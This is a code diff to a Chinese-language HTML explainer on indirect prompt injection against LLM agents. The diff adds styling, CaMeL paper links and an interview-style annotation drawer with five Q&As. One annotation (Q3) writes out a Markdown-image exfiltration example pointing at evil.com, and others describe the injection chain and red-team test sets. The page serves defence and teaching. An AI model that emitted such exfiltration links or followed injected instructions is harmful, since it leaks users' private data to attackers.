@@ -204,6 +204,113 @@
     .svg-node { cursor: pointer; transition: opacity .15s; }
     .svg-node:hover { opacity: .88; }
     .svg-node.active .hl { stroke: var(--accent); stroke-width: 2.2; fill: rgba(217, 119, 87, 0.08); }
+  
+    /* External inline links & Deep-Sea Blue Interview Margin Comments (批注旁枝) */
+    a.ext-link {
+      color: #b85a3a;
+      text-decoration: none;
+      font-weight: 600;
+      border-bottom: 1px dashed rgba(184, 90, 58, 0.45);
+      transition: all 0.15s;
+    }
+    a.ext-link:hover { color: #d97757; border-bottom-style: solid; }
+    .qa-pin {
+      display: inline-flex;
+      align-items: center;
+      gap: 4px;
+      font-family: inherit;
+      font-size: 11.5px;
+      font-weight: 600;
+      padding: 2.5px 9px;
+      border-radius: 999px;
+      background: #eef5fc;
+      color: #1d5b96;
+      border: 1px solid #c6ddf5;
+      cursor: pointer;
+      transition: all 0.15s;
+      white-space: nowrap;
+      line-height: 1.4;
+    }
+    .qa-pin:hover, .qa-pin.open {
+      background: #1d5b96;
+      color: #fff;
+      border-color: #1d5b96;
+    }
+    .qa-pin-group {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      flex-wrap: wrap;
+      margin-left: auto;
+    }
+    .qa-drawer {
+      position: fixed;
+      top: 62px;
+      right: 16px;
+      width: 356px;
+      max-width: calc(100vw - 32px);
+      max-height: calc(100vh - 80px);
+      overflow-y: auto;
+      background: #fbfdff;
+      border: 1px solid #c6ddf5;
+      border-left: 4px solid #1d5b96;
+      border-radius: 10px;
+      box-shadow: 0 12px 32px rgba(20, 48, 84, 0.12);
+      padding: 15px 16px;
+      z-index: 99;
+      display: none;
+    }
+    .qa-drawer.open { display: block; animation: qaSlideIn 0.16s ease-out; }
+    @keyframes qaSlideIn { from { opacity: 0; transform: translateX(10px); } to { opacity: 1; transform: translateX(0); } }
+    .qa-drawer-top {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 10px;
+      padding-bottom: 8px;
+      border-bottom: 1px solid #deecf9;
+    }
+    .qa-tag {
+      font-size: 11px;
+      font-weight: 700;
+      color: #1d5b96;
+      background: #eef5fc;
+      padding: 2px 8px;
+      border-radius: 999px;
+    }
+    .qa-controls { display: flex; align-items: center; gap: 4px; }
+    .qa-ctrl-btn {
+      width: 24px;
+      height: 24px;
+      border-radius: 6px;
+      border: 1px solid #c6ddf5;
+      background: #fff;
+      color: #1d5b96;
+      font-size: 12px;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .qa-ctrl-btn:hover { background: #eef5fc; color: #123e6b; }
+    .qa-q {
+      font-size: 13.6px;
+      font-weight: 700;
+      color: #132238;
+      margin-bottom: 10px;
+      line-height: 1.5;
+    }
+    .qa-list {
+      margin: 0;
+      padding-left: 16px;
+      font-size: 12.6px;
+      color: #4a4945;
+      line-height: 1.62;
+    }
+    .qa-list li { margin-bottom: 7px; }
+    .qa-list strong { color: #132238; }
+
   </style>
 </head>
 <body>
@@ -215,7 +322,7 @@
         <a href="#s-types">02 三类攻击面</a>
         <a href="#s-def">03 架构级四层防御</a>
         <a href="#s-red">04 红队评测</a>
-      </div>
+      <button class="qa-pin" id="_qa_nav_btn" style="margin-left:4px;">批注 (5)</button></div>
     </div>
   </nav>
 
@@ -225,7 +332,7 @@
       <div class="sec-head">
         <h2><span class="sec-num">01</span>间接提示词注入链路与“致命三要素（The Lethal Trifecta）”</h2>
         <span class="sec-hint">根因：LLM 把“指令”和“外部数据”混在同一段 Token 流里，没有硬件级边界</span>
-      </div>
+      <span class="qa-pin-group"><button class="qa-pin" data-qa="0">批注 · Q1</button><button class="qa-pin" data-qa="1">批注 · Q2</button></span></div>
 
       <div class="split">
         <div class="diagram-box">
@@ -304,7 +411,7 @@
               <td><strong>间接注入（Indirect）</strong></td>
               <td>Agent 主动读取的网页、邮件、工单、PDF、RAG 文档</td>
               <td><strong>最高危</strong>：受害用户本人毫不知情，Agent 以用户权限替攻击者窃密</td>
-              <td>打断致命三要素 + CaMeL 隔离 + 高危动作强制 HITL</td>
+              <td>打断致命三要素 + <a class="ext-link" href="https://arxiv.org/abs/2503.18813" target="_blank" rel="noopener noreferrer">CaMeL ↗</a> 隔离 + 高危动作强制 HITL</td>
             </tr>
             <tr>
               <td><strong>工具/记忆投毒</strong></td>
@@ -322,7 +429,7 @@
       <div class="sec-head">
         <h2><span class="sec-num">03</span>架构级四层纵深防御（含 DeepMind CaMeL 思想）</h2>
         <span class="sec-hint">纯靠 Prompt 写“不要听网页里的指令”在红队测试下拦截率远低于 100%</span>
-      </div>
+      <span class="qa-pin-group"><button class="qa-pin" data-qa="2">批注 · Q3</button><button class="qa-pin" data-qa="3">批注 · Q4</button></span></div>
 
       <div class="grid-2">
         <div class="card">
@@ -331,7 +438,7 @@
         </div>
         <div class="card">
           <h3><span class="pill pill-b">防线 2</span> 控制流与数据流分离（CaMeL）</h3>
-          <p>DeepMind <em>CaMeL</em>（arXiv:2503.18813）方案：由特权规划器先基于可信用户指令生成受限执行计划；不可信外部文本交给<strong>无工具权限的隔离 LLM（Quarantined LLM）</strong>只做结构化字段提取，并追踪污点数据流向。</p>
+          <p>DeepMind <em>CaMeL</em>（<a class="ext-link" href="https://arxiv.org/abs/2503.18813" target="_blank" rel="noopener noreferrer">arXiv:2503.18813 ↗</a>）方案：由特权规划器先基于可信用户指令生成受限执行计划；不可信外部文本交给<strong>无工具权限的隔离 LLM（Quarantined LLM）</strong>只做结构化字段提取，并追踪污点数据流向。</p>
         </div>
         <div class="card">
           <h3><span class="pill pill-r">防线 3</span> 封堵隐蔽外泄通道</h3>
@@ -349,7 +456,7 @@
       <div class="sec-head">
         <h2><span class="sec-num">04</span>注入防护评测与回归验证</h2>
         <span class="sec-hint">把安全攻防纳入自动化 Evals，上线前必跑红队回归集</span>
-      </div>
+      <span class="qa-pin-group"><button class="qa-pin" data-qa="4">批注 · Q5</button></span></div>
 
       <div class="grid-3">
         <div class="card">
@@ -431,6 +538,54 @@
       });
     }, { rootMargin: '-15% 0px -70% 0px' });
     document.querySelectorAll('section').forEach(s => obs.observe(s));
+  
+    (() => {
+      const _qaData = [{"sec": "01 间接提示词注入链路与“致命三要素（The ", "q": "Q1：为什么说只靠优化 Prompt 或训练更强模型，永远无法 100% 根治 Prompt Injection？", "pts": ["<strong>底层根因：</strong>Transformer 处理的是一维连续 Token 序列，没有 CPU 那样的“代码段 vs 数据段”物理隔离；外部网页/邮件/工单一旦经由工具返回进入上下文，模型就永远存在把恶意数据误当作新指令的概率。"]}, {"sec": "01 间接提示词注入链路与“致命三要素（The ", "q": "Q2：什么是“致命三要素（The Lethal Trifecta）”？如何从架构上打断它？", "pts": ["<strong>三要素：</strong>① 接触不可信外部内容（网页/邮件/Issue）；② 拥有私有敏感数据访问权；③ 具备对外通信/外泄通道（发邮件、调外网 HTTP、甚至外链 Markdown 图片）。", "<strong>打断方式：</strong>按最小权限拆分 Subagent——读不可信外部内容的子 Agent 绝不挂载私密库和外发工具，从拓扑上斩断窃密链。"]}, {"sec": "03 架构级四层纵深防御（含 DeepMind ", "q": "Q3：即使禁用了所有发邮件和 curl 工具，攻击者还能怎么通过回复把私密数据偷出去？", "pts": ["<strong>隐蔽外链外泄：</strong>诱导模型在回复里输出 Markdown 图片 ![x](https://evil.com/steal?d=<私有数据>)，用户浏览器渲染时自动发起 GET 请求把敏感信息传给攻击者。前端必须禁止自动加载非白名单域名外链图片。"]}, {"sec": "03 架构级四层纵深防御（含 DeepMind ", "q": "Q4：Google DeepMind 的 CaMeL 架构是怎么从设计上防御间接提示词注入的？", "pts": ["<strong>控制流与数据流分离：</strong>由 Privileged LLM 仅基于可信用户指令生成受限执行计划（绝不看原始不可信文本）；将不可信外部数据交给完全无工具权限的 Quarantined LLM 做结构化提取，并用能力标签追踪污点数据流向。"]}, {"sec": "04 注入防护评测与回归验证", "q": "Q5：如何持续验证系统的防注入能力没有退化？", "pts": ["<strong>红队回归 + 金丝雀令牌：</strong>建立包含间接注入、编码绕过、MCP 工具投毒的自动化红队评测集，在沙箱埋入虚假 Canary Secret 检测外泄，同时跑正常业务集平衡误杀率。"]}];
+      const _drawer = document.createElement('aside');
+      _drawer.className = 'qa-drawer';
+      _drawer.innerHTML = `
+        <div class="qa-drawer-top">
+          <span class="qa-tag" id="_qa_tag"></span>
+          <div class="qa-controls">
+            <button class="qa-ctrl-btn" id="_qa_prev" title="上一题">‹</button>
+            <button class="qa-ctrl-btn" id="_qa_next" title="下一题">›</button>
+            <button class="qa-ctrl-btn" id="_qa_close" title="关闭">×</button>
+          </div>
+        </div>
+        <div class="qa-q" id="_qa_q"></div>
+        <ul class="qa-list" id="_qa_list"></ul>
+      `;
+      document.body.appendChild(_drawer);
+      let _cur = -1;
+      const _pins = document.querySelectorAll('.qa-pin[data-qa]');
+      const _navBtn = document.getElementById('_qa_nav_btn');
+      function _open(i) {
+        _cur = (i + _qaData.length) % _qaData.length;
+        const d = _qaData[_cur];
+        document.getElementById('_qa_tag').textContent = `批注 · ${_cur + 1}/${_qaData.length} · ${d.sec}`;
+        document.getElementById('_qa_q').textContent = d.q;
+        document.getElementById('_qa_list').innerHTML = d.pts.map(p => `<li>${p}</li>`).join('');
+        _drawer.classList.add('open');
+        _pins.forEach(p => p.classList.toggle('open', Number(p.dataset.qa) === _cur));
+        if (_navBtn) _navBtn.classList.add('open');
+      }
+      function _close() {
+        _cur = -1;
+        _drawer.classList.remove('open');
+        _pins.forEach(p => p.classList.remove('open'));
+        if (_navBtn) _navBtn.classList.remove('open');
+      }
+      _pins.forEach(p => p.addEventListener('click', () => {
+        const idx = Number(p.dataset.qa);
+        if (_cur === idx) _close(); else _open(idx);
+      }));
+      if (_navBtn) _navBtn.addEventListener('click', () => { if (_cur >= 0) _close(); else _open(0); });
+      document.getElementById('_qa_prev').addEventListener('click', () => _open(_cur - 1));
+      document.getElementById('_qa_next').addEventListener('click', () => _open(_cur + 1));
+      document.getElementById('_qa_close').addEventListener('click', _close);
+      document.addEventListener('keydown', e => { if (e.key === 'Escape' && _cur >= 0) _close(); });
+    })();
+
   </script>
 </body>
 </html>
